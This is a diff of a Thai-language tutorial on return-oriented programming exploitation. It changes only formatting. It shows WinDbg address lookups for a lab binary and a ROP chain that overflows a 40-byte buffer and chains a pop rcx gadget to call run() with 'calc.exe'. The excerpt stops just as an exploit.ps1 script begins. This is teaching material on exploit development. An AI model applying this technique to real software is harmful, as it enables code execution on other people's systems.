@@ -118,7 +118,7 @@ $ ROPgadget --binary rop.exe | grep ": pop rcx ;" | grep "ret$"
 
 ส่วน address ของ `run` กับ string `"calc.exe"` ก็ถามจาก `WinDbg` ได้เลยครับ
 
-```text
+```text title="WinDbg"
 0:000> x rop!run
 00000001`40001000 rop!run (char *)
 0:000> x rop!hint
@@ -133,12 +133,12 @@ $ ROPgadget --binary rop.exe | grep ": pop rcx ;" | grep "ret$"
 
 ได้ของครบแล้วก็เอามาต่อกันครับ
 
-```text
- buff      "A" x 40
- +0x28     0x1400708ac    pop rcx ; clc ; ret     <- ทับ Return Address
- +0x30     0x140086008    "calc.exe"              <- ถูก pop เข้า rcx
- +0x38     0x140001026    ret                     <- จัด Stack Alignment
- +0x40     0x140001000    run()
+```stack title="ROP Chain"
+buff | "A" x 40
+! +0x28 | 0x1400708ac | `pop rcx ; clc ; ret` ทับ Return Address
++0x30 | 0x140086008 | `"calc.exe"` ถูก pop เข้า `rcx`
++0x38 | 0x140001026 | `ret` จัด Stack Alignment
+* +0x40 | 0x140001000 | `run()`
 ```
 
 ```powershell title="exploit.ps1"
